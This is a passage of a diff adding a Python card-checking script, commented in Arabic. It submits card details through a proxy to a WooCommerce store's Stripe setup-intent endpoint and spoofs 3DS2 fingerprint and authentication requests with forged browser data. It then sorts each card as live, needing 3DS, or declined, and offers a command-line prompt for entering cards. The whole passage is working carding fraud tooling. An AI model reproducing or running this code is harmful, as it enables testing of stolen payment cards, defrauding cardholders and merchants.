+                'user-agent': ua,
+                'x-requested-with': 'XMLHttpRequest',
+            },
+            data={
+                'action': 'wc_stripe_create_and_confirm_setup_intent',
+                'wc-stripe-payment-method': idpm,
+                'wc-stripe-payment-type': 'card',
+                '_ajax_nonce': create_payment_intent,
+            },
+            timeout=timeout,
+        )
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Confirm error ⚠️ ({type(e).__name__})'
+
+    # 7) تحليل النتيجة
+    try:
+        res = resp.json()
+    except ValueError:
+        return 'Empty response ⚠️'
+
+    data = res.get("data", {}) or {}
+    setup_status = data.get("status") or ""
+    seti_id = data.get("id")
+    client_secret = data.get("client_secret")
+    next_action = data.get("next_action", {}) or {}
+    action_type = next_action.get("type") or ""
+    use_stripe_sdk = next_action.get("use_stripe_sdk", {}) or {}
+
+    # 7a) نجاح مباشر
+    if setup_status == "succeeded":
+        return "succeeded"
+
+    # 7b) 3DS
+    if setup_status == "requires_action" or action_type == "use_stripe_sdk":
+        three_ds_source = use_stripe_sdk.get("three_d_secure_2_source")
+        merchant = use_stripe_sdk.get("merchant")
+
+        if three_ds_source and merchant:
+            # fingerprint
+            try:
+                ss.post(
+                    f'https://hooks.stripe.com/3d_secure_2/fingerprint/{merchant}/{three_ds_source}',
+                    headers={
+                        'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8',
+                        'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                        'content-type': 'application/x-www-form-urlencoded',
+                        'origin': 'https://acs.sibs.pt',
+                        'referer': 'https://acs.sibs.pt/',
+                        'user-agent': ua,
+                    },
+                    data={
+                        'threeDSMethodData': 'eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjA2MzBhNjJkLTMxYTAtNGNlMS1hOWE2LTI5N2FmNDI4ZTg0YSJ9',
+                    },
+                    timeout=timeout,
+                )
+            except Exception:
+                pass
+
+            # authenticate
+            try:
+                ss.post(
+                    'https://api.stripe.com/v1/3ds2/authenticate',
+                    headers={
+                        'accept': 'application/json',
+                        'content-type': 'application/x-www-form-urlencoded',
+                        'origin': 'https://js.stripe.com',
+                        'referer': 'https://js.stripe.com/',
+                        'user-agent': ua,
+                    },
+                    data=urlencode({
+                        "source": three_ds_source,
+                        "browser": (
+                            '{"fingerprintAttempted":true,"fingerprintData":'
+                            '"eyJ0aHJlZURTU2VydmVyVHJhbnNJRCI6IjA2MzBhNjJkLTMxYTAtNGNlMS1hOWE2LTI5N2FmNDI4ZTg0YSJ9",'
+                            '"challengeWindowSize":"05","threeDSCompInd":"Y",'
+                            '"browserJavaEnabled":false,"browserJavascriptEnabled":true,'
+                            '"browserLanguage":"en-US","browserColorDepth":"32",'
+                            '"browserScreenHeight":"864","browserScreenWidth":"1536",'
+                            f'"browserTZ":"-420","browserUserAgent":"{ua}"}}'
+                        ),
+                        "one_click_authn_device_support[hosted]": "true",
+                        "one_click_authn_device_support[same_origin_frame]": "false",
+                        "one_click_authn_device_support[spc_eligible]": "true",
+                        "one_click_authn_device_support[webauthn_eligible]": "false",
+                        "one_click_authn_device_support[publickey_credentials_get_allowed]": "true",
+                        "frontend_execution": "eyJmaW5nZXJwcmludE91dGNvbWUiOiJjYXB0dXJlZCIsImZpbmdlcnByaW50Q29tcGxldGVkQXQiOjE3NzgxNTg2NzE3MzcsImZpbmdlcnByaW50VGltZW91dCI6MTAsImZpbmdlcnByaW50U3RhcnRlZEF0IjoxNzc4MTU4NjY4NTI2fQ==",
+                        "key": STRIPE_PK,
+                        "_stripe_account": merchant,
+                    }),
+                    timeout=timeout,
+                )
+            except Exception:
+                pass
+
+            # جلب حالة payment_intent النهائية
+            if seti_id and client_secret:
+                try:
+                    pr = ss.get(
+                        f'https://api.stripe.com/v1/payment_intents/{seti_id}',
+                        params={
+                            'is_stripe_sdk': 'false',
+                            'client_secret': client_secret,
+                            'key': STRIPE_PK,
+                            '_stripe_account': merchant,
+                        },
+                        headers={
+                            'accept': 'application/json',
+                            'user-agent': ua,
+                        },
+                        timeout=timeout,
+                    )
+                    try:
+                        pd = pr.json()
+                    except ValueError:
+                        pd = {}
+                    st = pd.get("status") or ""
+                    if st == "succeeded":
+                        return "succeeded"
+                    if st == "requires_action":
+                        return "requires_action"
+                    err = pd.get("error") or {}
+                    if err:
+                        return err.get("message") or err.get("code") or "3DS failed"
+                except Exception:
+                    pass
+
+        return "requires_action"
+
+    # 7c) فشل
+    err = res.get("data", {}).get("error") if isinstance(res.get("data"), dict) else None
+    if isinstance(err, dict):
+        msg = err.get("message") or err.get("code") or "Declined"
+        return str(msg)[:160]
+
+    message = gstr(resp.text, '"message":"', '"')
+    if message:
+        return message
+
+    for text in DECLINE_MESSAGES:
+        if text in resp.text:
+            return text
+
+    return resp.text[:200] if resp.text else 'Empty response ⚠️'
+
+
+# ─────────────────── اسم بديل (توافق) ───────────────────
+check_card = Paymnt
+
+
+# ─────────────────── CLI للاختبار المستقل ───────────────────
+def _cli():
+    os.system('clear' if os.name == 'posix' else 'cls')
+    print(LOGO)
+    card = input(f"{C.YELLOW}╰─➤ Card (cc|mm|yy|cvv): {C.WHITE}").strip()
+    proxy = input(f"{C.YELLOW}╰─➤ Proxy (optional): {C.WHITE}").strip() or None
+    print(f"{C.GRAY}  ⏳ جاري الفحص...{C.RESET}")
     t0 = time.time()
-    r = check_card(card, am)
-    el = round(time.time() - t0, 2)
-    status, icon = classify(r)
-    print(f"\n{icon} [{status}] {r} ({el}s)")
+    result = Paymnt(card, proxy)
+    elapsed = round(time.time() - t0, 2)
+    status, color, icon = classify(result)
+    print(f"{C.GRAY}  ────────────────────────────{C.RESET}")
+    print(f"  {color}{C.BOLD}{icon} [{status}]{C.RESET} {C.WHITE}{card}{C.RESET}")
+    print(f"  {color}   ↳ {result}{C.RESET}")
+    print(f"  {C.GRAY}⏱️ {elapsed}s{C.RESET}")
+    print(f"{C.GRAY}  ────────────────────────────{C.RESET}")
+
+
+if __name__ == '__main__':
+    try:
+        _cli()
+    except KeyboardInterrupt:
+        print(f"\n{C.RED}  👋 مع السلامة{C.RESET}")
